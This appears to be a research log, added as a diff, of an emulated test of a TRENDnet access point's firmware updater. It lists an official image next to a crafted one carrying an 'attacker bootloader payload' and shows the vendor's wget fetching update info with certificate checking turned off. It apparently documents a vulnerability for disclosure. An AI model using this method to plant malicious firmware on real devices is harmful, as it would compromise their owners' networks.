@@ -1,0 +1,94 @@
+# Level-2 (qemu-user) check with the vendor's own binaries on the server host, 2026-12-28
+# qemu-aarch64 qemu-aarch64 version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3)
+
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/dumpimage -l images/official.bin
+FIT description: Flashing nor 100 10000
+Created:         Wed Jun 12 11:07:54 2024
+ Image 0 (script)
+  Description:  flash.scr
+  Created:      Wed Jun 12 11:07:54 2024
+  Type:         Script
+  Compression:  uncompressed
+  Data Size:    1734 Bytes = 1.69 kB = 0.00 MB
+  Hash algo:    crc32
+  Hash value:   898723a6
+ Image 1 (ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641)
+  Description:  openwrt-ipq-ipq60xx_64-ubi-root.img
+  Created:      Wed Jun 12 11:07:54 2024
+  Type:         Firmware
+  Compression:  uncompressed
+  Data Size:    34078720 Bytes = 33280.00 kB = 32.50 MB
+  Architecture: ARM
+  Load Address: unavailable
+  Hash algo:    crc32
+  Hash value:   eddac262
+(exit=0)
+
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/dumpimage -l images/evil_fit.bin
+FIT description: Flashing nor 100 10000
+Created:         Wed Jun 12 11:07:54 2024
+ Image 0 (script)
+  Description:  flash.scr
+  Created:      Wed Jun 12 11:07:54 2024
+  Type:         Script
+  Compression:  uncompressed
+  Data Size:    1734 Bytes = 1.69 kB = 0.00 MB
+  Hash algo:    crc32
+  Hash value:   898723a6
+ Image 1 (ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641)
+  Description:  openwrt-ipq-ipq60xx_64-ubi-root.img
+  Created:      Wed Jun 12 11:07:54 2024
+  Type:         Firmware
+  Compression:  uncompressed
+  Data Size:    34078720 Bytes = 33280.00 kB = 32.50 MB
+  Architecture: ARM
+  Load Address: unavailable
+  Hash algo:    crc32
+  Hash value:   eddac262
+ Image 2 (u-boot-poc)
+  Description:  Attacker bootloader payload (PoC)
+  Created:      Wed Jun 12 11:07:54 2024
+  Type:         Standalone Program
+  Compression:  uncompressed
+  Data Size:    65536 Bytes = 64.00 kB = 0.06 MB
+  Architecture: ARM
+  Load Address: unavailable
+  Entry Point:  unavailable
+  Hash algo:    crc32
+  Hash value:   17fd9cfb
+(exit=0)
+
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/dumpimage -c images/official.bin   # what platform.sh:463 runs
+stat: No such file or directory
+/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory
+(exit=0)
+
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/wget-ssl --no-check-certificate -T 10 -t 1 -O /dev/stdout https://127.0.0.1:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+--2026-12-28 20:31:57--  https://127.0.0.1:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+Connecting to 127.0.0.1:18443... connected.
+WARNING: cannot verify 127.0.0.1's certificate, issued by 'O=TRENDnet,CN=www.trendnet.com':
+  Self-signed certificate encountered.
+    WARNING: certificate common name 'www.trendnet.com' doesn't match requested host name '127.0.0.1'.
+HTTP request sent, awaiting response... 200 OK
+Length: 136 [text/plain]
+Saving to: 'STDOUT'
+filename: TEW921DAP_FW9.99B99.bin
+date: 2026-12-28
+md5: c04853532cd9cd916cf774d9d425725c
+size: 34148741
+release notes: release-note.txt
+
+     0K                                                       100%  508K=0s
+
+2026-12-28 20:31:57 (508 KB/s) - written to stdout [136/136]
+
+(exit=0)
+
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/wget-ssl -T 10 -t 1 -O /dev/null https://127.0.0.1:18443/autofw/TEW-921DAP/V1/firmware-info.txt   # same vendor wget, certificate validation left ON
+--2026-12-28 20:31:57--  https://127.0.0.1:18443/autofw/TEW-921DAP/V1/firmware-info.txt
+Connecting to 127.0.0.1:18443... connected.
+ERROR: cannot verify 127.0.0.1's certificate, issued by 'O=TRENDnet,CN=www.trendnet.com':
+  Self-signed certificate encountered.
+    ERROR: certificate common name 'www.trendnet.com' doesn't match requested host name '127.0.0.1'.
+To connect to 127.0.0.1 insecurely, use `--no-check-certificate'.
+(exit=5)
